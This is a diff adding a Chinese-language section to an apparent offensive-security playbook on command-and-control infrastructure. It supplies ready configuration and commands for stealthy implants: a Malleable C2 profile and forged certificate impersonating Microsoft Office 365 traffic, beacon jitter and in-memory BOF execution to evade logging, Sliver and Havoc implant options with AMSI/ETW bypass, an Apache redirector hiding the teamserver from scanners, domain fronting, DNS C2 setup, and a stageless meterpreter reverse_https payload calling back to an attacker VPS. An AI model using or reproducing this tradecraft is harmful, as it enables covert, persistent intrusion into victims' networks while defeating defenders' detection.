@@ -130,6 +130,47 @@ printf '| 通道 | 监听 | 可达网段 | entry_kind | 目标侧落点 | 重建
 printf '| suo5 | 127.0.0.1:1080 | 10.10.10.0/24 | target-http | http://<TARGET>/upload/shell.jsp | ./suo5 -t ... -l 127.0.0.1:1080 |\n' >> <RUN>/02-tunnel.md
 ```
 
+### 补充：offensive-c2-frameworks 的可执行细节
+
+**要长期隐蔽回连（本卡 §四最后一行）时，C2 这一层要配的东西**
+
+```text
+# Malleable C2 profile 的核心几项（伪装成 O365 流量，抄结构别抄域名）
+set sleeptime "60000";  set jitter "37";  set data_jitter "50";
+https-certificate { set CN "outlook.office365.com"; set O "Microsoft Corporation"; set validity "365"; }
+http-get { set uri "/owa/auth/logon.aspx /autodiscover/autodiscover.xml";
+  client { metadata { base64url; prepend "session="; header "Cookie"; } }
+  server { header "Server" "Microsoft-IIS/10.0"; header "X-Powered-By" "ASP.NET"; } }
+http-post { set uri "/owa/service.svc"; client { id { base64url; prepend "token="; header "Cookie"; } } }
+```
+
+- 心跳纪律：`sleep 300 45`（300 s 基点 ±45% 抖动 = 165–435 s），抖动越高越难被 beacon 分析抓；`data_jitter` 让包长也别恒定。
+- Beacon 选型：HTTP(S) 通用；DNS 低带宽高隐蔽（受限网络）；SMB/TCP 走内网不求出网。内网链路用命名管道串：`beacon> link 10.10.10.50 \\.\pipe\msagent_89`。
+- **BOF 优于 spawn 子进程**：`x86_64-w64-mingw32-gcc -c bof.c -o bof.o` 再 `beacon> inline-execute bof.o`——不落子进程、不进 4688；同思路的 BOF 集合（situational-awareness / InlineWhispers / BOF_Collection）先 `armory install` 或手动编。
+- Sliver 侧：`generate --http https://cdn.example.com --os windows --arch amd64 --seconds 60 --jitter 30`（还有 `--mtls`/`--wg`/`--dns`）；多人协作 `new-operator`；`portfwd add --bind 127.0.0.1:9050 --remote <INNER>:445` + `socks5 start` 当临时隧道。
+- Havoc/Demon 的 sleep 混淆：Ekko / Zilean / Foliage（睡眠期间把 agent 内存加密）+ indirect syscalls + stack spoofing + 硬件断点式 AMSI/ETW 绕过（比内存 patch 更抗扫描）。
+
+**重定向器（把 teamserver 藏在合法站点后面）**
+
+```apache
+RewriteCond %{HTTP_USER_AGENT} (curl|wget|python|scanner|nikto|nmap) [NC]
+RewriteRule ^.*$ https://www.microsoft.com/ [L,R=302]
+RewriteCond %{REQUEST_URI} ^/owa/auth/logon\.aspx$ [OR]
+RewriteCond %{REQUEST_URI} ^/owa/service\.svc$
+RewriteRule ^.*$ https://<TEAMSERVER>:443%{REQUEST_URI} [P,L]
+RewriteRule ^.*$ https://www.microsoft.com/ [L,R=302]
+```
+
+只有命中 profile 里那几个 URI 才转发，其余（含扫描器 UA）全 302 到真站——注意 `%{HTTP_USER_AGENT}` 过滤要与你 implant 的 UA 对得上。
+
+**域前置/域名借用**：外包 TLS SNI 是合法高信誉域，内层 `Host` 指向自己的 CDN 租户（`header "Host" "your-tenant.cdn-provider.net"`）；域名借用 = 找信任域下悬空 CNAME/A 记录（`asset-family-expansion` 的接管面）。
+
+**DNS C2 的 DNS 侧准备**：`dns.<DOMAIN> NS ns1.<DOMAIN>` → `ns1 A <VPS>`；验证 `dig A test.dns.<DOMAIN> @8.8.8.8` 能到自己的服务器，再起 listener（CS 的 Beacon DNS / `sliver > dns --domains dns.<DOMAIN>`）。implant 侧走 DoH 解析可让本地 DNS 日志看不到。
+
+**证书**：`certbot certonly --standalone -d cdn-static.example.com` 拿真证书；内部重定向器用自签但把 subject 对齐伪装目标（`-subj "/O=Microsoft Corporation/CN=outlook.office365.com"` + `subjectAltName`），CS 用 `openssl pkcs12` + `keytool -importkeystore` 导入；`StagerVerifySSLCert=true` 配 `HandlerSSLCert` 可防中间设备劫持 stage。
+
+**msfvenom/handler 一条对照**：staged 小但要多一次 staging 握手（易被流量设备抓到），OPSEC 优先 stageless——`-p windows/x64/meterpreter_reverse_https LHOST=<VPS> LPORT=443 HttpUserAgent="Mozilla/5.0 …"`，handler 侧 `set ExitOnSession false` + `AutoRunScript post/windows/manage/migrate`。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
